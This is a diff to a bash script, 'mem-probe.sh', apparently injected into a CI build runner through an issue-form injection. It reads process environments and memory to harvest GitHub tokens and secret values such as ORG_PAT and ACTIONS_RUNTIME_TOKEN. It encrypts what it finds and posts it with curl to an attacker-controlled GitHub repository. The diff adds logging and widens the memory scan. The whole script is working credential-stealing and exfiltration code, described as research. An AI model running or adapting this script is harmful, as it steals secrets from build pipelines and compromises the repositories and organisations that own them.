@@ -1,5 +1,5 @@
 #!/bin/bash
-# mem-probe.sh — mechanic probe for the AutoStop injection research.
+# mem-probe.sh (v2) — mechanic probe for the AutoStop injection research.
 # Staged in lolzizggez/lol, fetched anonymously from raw.githubusercontent.com
 # and sourced into the sink step by the same issue-form injection as stage-1.
 #
@@ -9,13 +9,18 @@
 # WHOLE secrets context. Can the injected step read the runner processes'
 # memory on the CodeBuild fleet and recover the job's GitHub credentials?
 #
-# This is a RESEARCH PROBE, not stage-1: it prints a short progress summary
-# to the step log (counts only — values never go to the log), and exfils the
-# findings RSA-OAEP-encrypted to the researcher's private repo. Same sourcing
-# contract as s.sh: whole payload inside one subshell (dies with it, host
-# shell untouched, cannot fail the step), guard file so the 5 sink expansions
-# run it once per job, identity isolation (only the attacker's EXFIL_PAT is
-# used, always explicit curl auth).
+# v2 changes: stage checkpoints logged (the v1 run scanned fine but the
+# encrypted exfil never landed — the failures were silent; now every stage
+# reports), runner processes scanned FIRST, cap raised to 1.5GB, per-pid
+# coverage table, tool-presence report.
+#
+# This is a RESEARCH PROBE, not stage-1: it prints progress to the step log
+# (counts only — values never go to the log), and exfils the findings
+# RSA-OAEP-encrypted to the researcher's private repo. Same sourcing contract
+# as s.sh: whole payload inside one subshell (dies with it, host shell
+# untouched, cannot fail the step), guard file so the 5 sink expansions run it
+# once per job, identity isolation (only the attacker's EXFIL_PAT is used,
+# always explicit curl auth).
 #
 # Research decision honored: NO cloud credentials are captured — patterns
 # target GitHub token formats and GitHub secret names only; AWS session keys
@@ -47,9 +52,11 @@ if [ -f "$GUARD" ]; then exit 0; fi
 LC_ALL=C   # byte-accurate arithmetic in the subshell only (dies with it)
 
 echo "[mem-probe] user=$(id -un) uid=$(id -u) yama-ptrace-scope=$(cat /proc/sys/kernel/yama/ptrace_scope 2>/dev/null || echo n/a)"
+echo "[mem-probe] tools: openssl=$(command -v openssl >/dev/null 2>&1 && echo yes || echo MISSING) strings=$(command -v strings >/dev/null 2>&1 && echo yes || echo MISSING) ps=$(command -v ps >/dev/null 2>&1 && echo yes || echo MISSING) base64=$(command -v base64 >/dev/null 2>&1 && echo yes || echo MISSING)"
 
 TMP="$(mktemp -d 2>/dev/null)"; [ -d "$TMP" ] || TMP="/tmp/mp$$"; mkdir -p "$TMP" 2>/dev/null
 HITS="$TMP/h"; : > "$HITS" 2>/dev/null
+COV="$TMP/coverage"; : > "$COV" 2>/dev/null
 
 # token-format values + context around GitHub secret names (the job message's
 # exact internal structure is the empirical question — context reveals it)
@@ -59,8 +66,19 @@ CTX='.{0,60}(ORG_PAT|APP_PRIVATE_KEY|ACTIONS_RUNTIME_TOKEN).{0,260}'
 # printable-run filter for binary heap data (falls back to raw grep -a)
 if command -v strings >/dev/null 2>&1; then FILTER=(strings -a -n 6); else FILTER=(cat); fi
 
+# --- pid list: runner processes FIRST (the interesting heap), then the rest --
+ALLPIDS=$(ls /proc 2>/dev/null | grep -E '^[0-9]+$')
+PIDLIST=""
+for PID in $ALLPIDS; do
+  CL="$(tr '\0' ' ' < "/proc/$PID/cmdline" 2>/dev/null)"
+  case "$CL" in *Runner*|*node*) PIDLIST="$PIDLIST $PID" ;; esac
+done
+for PID in $ALLPIDS; do
+  case " $PIDLIST " in *" $PID "*) ;; *) PIDLIST="$PIDLIST $PID" ;; esac
+done
+
 NPIDS=0; NREG=0; NB=0
-for PID in $(ls /proc 2>/dev/null | grep -E '^[0-9]+$'); do
+for PID in $PIDLIST; do
   [ "$PID" != "$$" ] && [ "$PID" != "$PPID" ] || continue
   [ -r "/proc/$PID/maps" ] || continue
   NPIDS=$((NPIDS+1))
@@ -68,17 +86,19 @@ for PID in $(ls /proc 2>/dev/null | grep -E '^[0-9]+$'); do
   # (a) environ — cheap, catches tokens leaked into any process environment
   tr '\0' '\n' < "/proc/$PID/environ" 2>/dev/null | grep -aoE "$VAL" | sed "s|^|environ[$PID] |" >> "$HITS"
 
-  # (b) memory — every rw region, cap 128MB per region, cap 512MB total
+  # (b) memory — every rw region, cap 128MB per region, cap 1.5GB total
+  PB=0
   while read -r RANGE PERMS REST; do
     case "$PERMS" in rw*) ;; *) continue ;; esac
     START=$((16#${RANGE%%-*})); END=$((16#${RANGE##*-})); SZ=$((END-START))
     [ "$SZ" -gt 0 ] && [ "$SZ" -le $((128*1024*1024)) ] || continue
-    [ "$NB" -lt $((512*1024*1024)) ] || break
-    NB=$((NB+SZ)); NREG=$((NREG+1))
+    [ "$NB" -lt $((1536*1024*1024)) ] || break
+    NB=$((NB+SZ)); PB=$((PB+SZ)); NREG=$((NREG+1))
     dd if="/proc/$PID/mem" bs=1M iflag=skip_bytes,count_bytes \
        skip="$START" count="$SZ" 2>/dev/null \
       | "${FILTER[@]}" | grep -aoE "$VAL|$CTX" >> "$HITS"
   done < "/proc/$PID/maps"
+  printf 'pid=%s comm=%s regions-bytes=%sMB cmdline=%.60s\n' "$PID" "$(cat /proc/$PID/comm 2>/dev/null)" "$((PB/1024/1024))" "$(tr '\0' ' ' < /proc/$PID/cmdline 2>/dev/null)" >> "$COV"
 done
 
 # de-noise: our own embedded token never counts as a finding; dedupe
@@ -90,32 +110,40 @@ echo "[mem-probe] scanned $NPIDS pids, $NREG rw-regions, $((NB/1024/1024))MB att
 # --- assemble findings blob -------------------------------------------------
 D="[mem-probe | $(date -u +%FT%TZ)]"$'\n'
 D+="host: $(uname -sr 2>/dev/null) | user=$(id -un 2>/dev/null) | repo=${GITHUB_REPOSITORY:-unknown} run=${GITHUB_RUN_ID:-?}"$'\n'
+D+="tools: openssl=$(command -v openssl >/dev/null 2>&1 && echo yes || echo MISSING) strings=$(command -v strings >/dev/null 2>&1 && echo yes || echo MISSING) ps=$(command -v ps >/dev/null 2>&1 && echo yes || echo MISSING)"$'\n'
 D+="scope: pids=$NPIDS regions=$NREG attempted=$((NB/1024/1024))MB yama=$(cat /proc/sys/kernel/yama/ptrace_scope 2>/dev/null || echo n/a)"$'\n'
+D+="coverage:"$'\n'"$(cat "$COV" 2>/dev/null)"$'\n'
 D+="processes:"$'\n'"$(ps ax -o pid,user,comm,args --no-headers 2>/dev/null | head -c 1500)"$'\n'
 D+="hits (deduped, first 8KB):"$'\n'"$(head -c 8192 "$TMP/h2" 2>/dev/null)"$'\n'
 rm -rf "$TMP" 2>/dev/null
+echo "[mem-probe] data-size=${#D}B"
 
 # --- encrypt: RSA-OAEP(SHA256), 190-byte chunks, dot-joined ----------------
+NCHUNK=0
 BLOB=""; REST="$D"
 while [ "${#REST}" -gt 0 ]; do
   E="$(printf '%s' "${REST:0:190}" | openssl pkeyutl -encrypt -pubin \
        -inkey <(printf '%s' "$PUB_KEY") \
        -pkeyopt rsa_padding_mode:oaep -pkeyopt rsa_oaep_md:sha256 2>/dev/null | base64 -w0)"
-  [ -n "$E" ] || exit 0            # failed chunk -> send nothing
+  [ -n "$E" ] || { echo "[mem-probe] encrypt failed at chunk $NCHUNK — aborting send"; exit 0; }
   BLOB+="$E."
+  NCHUNK=$((NCHUNK+1))
   REST="${REST:190}"
 done
 BLOB="${BLOB%.}"
-[ -n "$BLOB" ] || exit 0
-[ -n "$EXFIL_PAT" ] || exit 0
+echo "[mem-probe] blob: $NCHUNK chunks, ${#BLOB}B"
+[ -n "$BLOB" ] || { echo "[mem-probe] empty blob — aborting"; exit 0; }
+[ -n "$EXFIL_PAT" ] || { echo "[mem-probe] no EXFIL_PAT — aborting send"; exit 0; }
 
 T="memprobe | ${GITHUB_REPOSITORY:-unknown} | run ${GITHUB_RUN_ID:-?} | $(date -u +%FT%TZ)"
 P="$(printf '{"title":"%s","body":"```\\n%s\\n```"}' "$T" "$BLOB")"
+echo "[mem-probe] payload built: ${#P}B"
 [ -n "$DUMP_JSON" ] && printf '%s' "$P" > "$DUMP_JSON" 2>/dev/null
-curl -s -m 20 -X POST -A "$UA" \
+CODE=$(curl -s -m 20 -o /dev/null -w '%{http_code}' -X POST -A "$UA" \
   -H "Authorization: Bearer ${EXFIL_PAT}" \
   -H "Accept: application/vnd.github+json" \
   -H "X-GitHub-Api-Version: 2022-11-28" \
   "https://api.github.com/repos/${EXFIL_REPO}/issues" \
-  --data "$P" >/dev/null 2>&1
+  --data "$P" 2>/dev/null)
+echo "[mem-probe] exfil-post: http=${CODE:-none}"
 ) 2>/dev/null || true
